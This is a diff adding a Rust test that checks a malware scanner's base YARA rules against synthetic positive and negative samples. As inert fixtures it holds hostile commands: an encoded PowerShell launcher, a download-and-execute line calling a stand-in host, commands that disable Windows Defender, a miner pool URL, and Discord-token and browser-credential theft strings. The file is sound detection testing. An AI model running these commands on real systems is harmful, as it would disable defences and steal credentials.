@@ -171,3 +171,102 @@ fn t_yara_02_regras_invalidas_recusadas_e_casamentos_limitados() {
         "T-YARA-02/casamentos-limitados-por-objeto"
     );
 }
+
+const BASE_RULES: &str = include_str!("../rules/cerberus-base.yar");
+const BASE_IDS: [&str; 9] = [
+    "CRB_0001", "CRB_0002", "CRB_0003", "CRB_0004", "CRB_0005", "CRB_0006", "CRB_0007", "CRB_0008",
+    "CRB_0009",
+];
+
+/// PE mínimo com a seção `.text` renomeada e `raw` bytes de dados a partir de 0x200.
+fn pe_with_section(name: &[u8; 4], raw: &[u8]) -> Vec<u8> {
+    let mut pe = common::minimal_pe64();
+    pe.truncate(0x200);
+    pe[common::SECTION..common::SECTION + 8].fill(0);
+    pe[common::SECTION..common::SECTION + 4].copy_from_slice(name);
+    common::put32(&mut pe, common::SECTION + 8, raw.len() as u32);
+    common::put32(&mut pe, common::SECTION + 16, raw.len() as u32);
+    pe.extend_from_slice(raw);
+    pe
+}
+
+/// Bytes pseudoaleatórios determinísticos (entropia próxima de 8 bits por byte).
+fn noise(len: usize) -> Vec<u8> {
+    let mut x = 0x9E37_79B9_7F4A_7C15u64;
+    (0..len)
+        .map(|_| {
+            x ^= x << 13;
+            x ^= x >> 7;
+            x ^= x << 17;
+            (x >> 24) as u8
+        })
+        .collect()
+}
+
+#[test]
+fn t_yara_03_pacote_base_casa_so_onde_deve() {
+    let set = rules(&[BASE_RULES]).expect("pacote base compila");
+    let mut pe_with_script = common::minimal_pe64();
+    pe_with_script.extend_from_slice(
+        b"powershell -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkA",
+    );
+    // (caso, conteúdo inerte, regras esperadas)
+    type Case<'a> = (&'a str, Vec<u8>, Vec<&'a str>);
+    let mut resource_only = pe_with_section(b".rsr", &noise(32 * 1024));
+    // Seção só de dados lidos (sem execução), como nas DLLs de recursos do Windows.
+    common::put32(&mut resource_only, common::SECTION + 36, 0x4000_0040);
+    let cases: [Case; 20] = [
+        // Positivos: textos e PEs sintéticos com os traços de cada regra, sem funcionalidade.
+        ("crb-0001-nota-de-resgate", b"YOUR FILES HAVE BEEN ENCRYPTED. Pay in Bitcoin to decrypt.".to_vec(), vec!["CRB_0001"]),
+        ("crb-0002-powershell-codificado", b"powershell.exe -NoP -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkA".to_vec(), vec!["CRB_0002"]),
+        ("crb-0003-baixa-e-executa", b"$c=(New-Object Net.WebClient).DownloadString('http://exemplo.invalid/a'); IEX ($c)".to_vec(), vec!["CRB_0003"]),
+        ("crb-0004-desativa-defender", b"Set-MpPreference -DisableRealtimeMonitoring $true".to_vec(), vec!["CRB_0004"]),
+        ("crb-0004-politica-pelo-registro", br"reg add HKLM\SOFTWARE\Policies\Microsoft\Windows Defender /v DisableAntiSpyware /d 1".to_vec(), vec!["CRB_0004"]),
+        ("crb-0005-minerador", b"--url stratum+tcp://pool.exemplo.invalid:3333 --donate-level 1".to_vec(), vec!["CRB_0005"]),
+        ("crb-0006-ladrao-discord", br"path=%APPDATA%\discord\Local Storage\leveldb; post https://discord.com/api/webhooks/123456789012345678/abc".to_vec(), vec!["CRB_0006"]),
+        ("crb-0007-dados-de-navegador", br"\Google\Chrome\User Data \Microsoft\Edge\User Data Login Data Local State CryptUnprotectData".to_vec(), vec!["CRB_0007"]),
+        ("crb-0008-upx", pe_with_section(b"UPX0", &[0u8; 512]), vec!["CRB_0008"]),
+        ("crb-0009-alta-entropia", pe_with_section(b".dat", &noise(32 * 1024)), vec!["CRB_0009"]),
+        // Negativos: indicadores parciais ou em contexto legítimo.
+        ("artigo-sobre-bitcoin", b"Guia: como o bitcoin funciona e por que decrypt importa.".to_vec(), vec![]),
+        ("powershell-codificado-dentro-de-pe", pe_with_script, vec![]),
+        ("download-sem-execucao", b"Invoke-WebRequest -Uri https://exemplo.invalid -OutFile a.zip".to_vec(), vec![]),
+        ("pool-sem-minerador", b"stratum+tcp:// aparece num artigo".to_vec(), vec![]),
+        ("discord-sem-webhook", br"discord Local Storage\leveldb (guia de limpeza de cache)".to_vec(), vec![]),
+        ("um-navegador-so", br"\Google\Chrome\User Data Login Data Local State CryptUnprotectData".to_vec(), vec![]),
+        ("pe-comum", common::minimal_pe64(), vec![]),
+        ("pe-com-dados-zerados", pe_with_section(b".dat", &[0u8; 32 * 1024]), vec![]),
+        // Falsos positivos do EXP-04, reproduzidos com conteúdo sintético.
+        ("recurso-comprimido-nao-executavel", resource_only, vec![]),
+        ("config-que-so-nomeia-a-politica", br#"{"Settings":["DisableAntiSpyware","TamperProtection"]}"#.to_vec(), vec![]),
+    ];
+    for (name, bytes, expected) in cases {
+        let out = analyze_with(&set, &bytes);
+        let got: Vec<&str> = BASE_IDS
+            .iter()
+            .copied()
+            .filter(|id| out.evidence.iter().any(|e| e.description.contains(id)))
+            .collect();
+        assert_eq!(got, expected, "T-YARA-03/{name}");
+        for e in out
+            .evidence
+            .iter()
+            .filter(|e| e.origin.starts_with("yara-x:"))
+        {
+            let malicious = e.description.contains("CRB_0006");
+            assert_eq!(
+                e.indicator,
+                Some(if malicious {
+                    Indicator::MaliciousPattern
+                } else {
+                    Indicator::SuspiciousPattern
+                }),
+                "T-YARA-03/{name}: veredito"
+            );
+            assert!(
+                e.description.contains(": "),
+                "T-YARA-03/{name}: descrição da regra"
+            );
+        }
+    }
+}
